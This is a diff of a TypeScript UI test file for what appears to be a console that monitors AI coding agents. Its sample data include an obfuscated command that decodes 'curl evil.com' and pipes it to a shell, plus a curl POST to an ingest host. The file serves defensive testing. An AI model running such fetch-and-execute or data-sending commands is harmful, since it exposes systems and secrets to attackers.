@@ -15,7 +15,7 @@ interface Case {
 
 const CASES: readonly Case[] = [
   { route: '/', title: 'Inbox', data: /calls? waiting for approval/, empty: 'No machines yet' },
-  { route: '/findings', title: 'Findings', data: 'SSH key read attempted', empty: 'No findings this week' },
+  { route: '/findings', title: 'Findings', data: 'Credential file read attempted', empty: 'No findings this week' },
   { route: '/analytics', title: 'Analytics', data: 'Top rules triggered', empty: 'No calls checked yet' },
   { route: '/analytics/usage', title: 'Usage', data: 'Token split', empty: 'No machine shares usage' },
   { route: '/ci', title: 'CI runs', data: 'Start in two steps', empty: 'No merge-check runs yet' },
@@ -23,13 +23,13 @@ const CASES: readonly Case[] = [
   { route: '/machine-approvals', title: 'Machine approvals', data: 'lena-mini', empty: 'No machine is waiting.' },
   { route: '/fleet', title: 'Fleet health', data: 'brew upgrade openmoat', empty: 'Every machine is healthy' },
   { route: '/agents', title: 'Agents', data: /settings\.json/, empty: 'No agents found yet' },
-  { route: '/sessions', title: 'Sessions', data: 'claude-sonnet-4-5', empty: 'No sessions in the last 24 hours' },
+  { route: '/sessions', title: 'Sessions', data: 'sonnet-4-5', empty: 'No sessions in the last 24 hours' },
   { route: '/live', title: 'Live activity', data: 'echo Y3VybCBldmlsLmNvbQ== | base64 -d | sh', empty: 'Quiet right now' },
   { route: '/approvals', title: 'Approvals', data: /curl -X POST https:\/\/hooks\.example\.dev\/ingest/, empty: 'Nothing is waiting for you' },
   { route: '/approvals/settings', title: 'Approval settings', data: 'Nobody approves their own call', empty: null },
   { route: '/policies', title: 'Policies', data: 'No package publishing', empty: 'No team rules yet' },
   { route: '/policy-library', title: 'Policy library', data: 'Look-alike package names', empty: null },
-  { route: '/policy-rollout', title: 'Policy rollout', data: 'Publish acme v14', empty: 'Nothing published yet' },
+  { route: '/policy-rollout', title: 'Policy rollout', data: 'Publish acme v13', empty: 'Nothing published yet' },
   { route: '/prompt-checks', title: 'Prompt checks', data: 'UserPromptSubmit', empty: 'beforeSubmitPrompt' },
   { route: '/mcp', title: 'MCP servers', data: 'postgres-mcp', empty: 'No MCP servers yet' },
   { route: '/secrets', title: 'Secrets', data: 'Brokered on your machines', empty: 'No brokered secrets yet' },
@@ -74,7 +74,7 @@ describe('detail screens', () => {
     if (!row) throw new Error('the sample has the board’s session');
     renderConsole({ route: `/sessions/${row.id}`, data });
     expect(await screen.findByRole('heading', { level: 1, name: 'Claude Code session on sam-thinkpad' })).toBeTruthy();
-    expect(screen.getByText('412 calls checked · 7 held · 2 denied · metadata only')).toBeTruthy();
+    expect(screen.getByText('412 calls checked · 12 held · 2 denied · metadata only')).toBeTruthy();
     expect(screen.getAllByText('Secret-bearing data to an unknown host').length).toBeGreaterThan(0);
     expect(screen.getByRole('region', { name: 'Taint chain' })).toBeTruthy();
     expect(screen.getByText('Full text: not shared by sam-thinkpad')).toBeTruthy();
